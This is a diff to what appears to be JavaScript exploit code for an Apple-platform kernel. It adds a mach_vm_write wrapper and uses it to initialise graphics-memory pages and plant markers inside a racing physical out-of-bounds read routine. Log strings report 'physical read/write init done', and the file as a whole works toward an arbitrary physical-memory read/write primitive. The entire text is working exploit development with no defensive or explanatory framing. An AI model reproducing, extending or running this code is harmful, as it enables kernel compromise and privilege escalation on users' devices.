@@ -425,6 +425,7 @@
   let MACH_MAKE_MEMORY_ENTRY_64 = func_resolve("mach_make_memory_entry_64");
   let MACH_PORT_DEALLOCATE = func_resolve("mach_port_deallocate");
   let MACH_VM_MAP = func_resolve("mach_vm_map");
+  let MACH_VM_WRITE = func_resolve("mach_vm_write");
   let MMAP = func_resolve("mmap");
   let MUNMAP = func_resolve("munmap");
   let MLOCK = func_resolve("mlock");
@@ -708,6 +709,9 @@
   function mach_vm_map(target_task, address, size, mask, flags, object, offset, copy, cur_protection, max_protection, inheritance) {
     return fcall(MACH_VM_MAP, target_task, address, size, mask, flags, object, offset, copy, cur_protection | max_protection << 32n, inheritance);
   }
+  function mach_vm_write(target_task, address, data, size) {
+    return fcall(MACH_VM_WRITE, target_task, address, data, size);
+  }
   function mmap(addr, len, prot, flags, fd, offset) {
     return fcall(MMAP, addr, len, prot, flags, fd, offset);
   }
@@ -978,8 +982,17 @@
     LOG("[+] pc_address: " + pc_address.hex());
     uwrite64(_marker_surface + 0x3F08n, 0x43504d3036000000n); // "CPM06\0\0\0"
     uwrite64(_marker_surface + 0x3F20n, pc_address);
-    memset_pattern8(pc_address, get_bigint_addr(random_marker), pc_size);
-    uwrite64(_marker_surface + 0x3F08n, 0x4950573032000000n); // "IPW02\0\0\0" — after memset
+    // PurpleGfxMem pages can't be written via user-space (memset_pattern8 hangs).
+    // Use mach_vm_write (kernel-level) to initialize pc_address with random_marker.
+    let init_buf = malloc(pc_size);
+    memset_pattern8(init_buf, get_bigint_addr(random_marker), pc_size);
+    let kr = mach_vm_write(mach_task_self(), pc_address, init_buf, pc_size);
+    if (kr != KERN_SUCCESS) {
+      LOG("[-] mach_vm_write to pc_address failed: " + kr.hex());
+      exit(0n);
+    }
+    free(init_buf);
+    uwrite64(_marker_surface + 0x3F08n, 0x4950573032000000n); // "IPW02\0\0\0" — after init
     free_target = pc_address;
     free_target_size = pc_size;
     uwrite64(free_target_sync_ptr, free_target);
@@ -989,6 +1002,8 @@
     uwrite64(_marker_surface + 0x3F08n, 0x4950573033000000n); // "IPW03\0\0\0" — physical read/write init done
   }
   let iov = calloc(1n, 0x10n);
+  let pc_marker_buf = calloc(1n, 0x8n);
+  uwrite64(pc_marker_buf, random_marker);
   let highiest_success_idx = 0n;
   let success_read_count = 0n;
   function physical_oob_read_mo(mo, mo_offset, size, offset, buffer) {
@@ -997,7 +1012,7 @@
     uwrite64(iov + 0x00n, pc_address + 0x3f00n);
     uwrite64(iov + 0x08n, offset + size);
     uwrite64(buffer, random_marker);
-    uwrite64(pc_address + 0x3f00n + offset, random_marker);
+    mach_vm_write(mach_task_self(), pc_address + 0x3f00n + offset, pc_marker_buf, 0x8n);
     let read_race_succeeded = false;
     let w = 0n;
     for (let try_idx = 0n; try_idx < highiest_success_idx + 100n; try_idx++) {
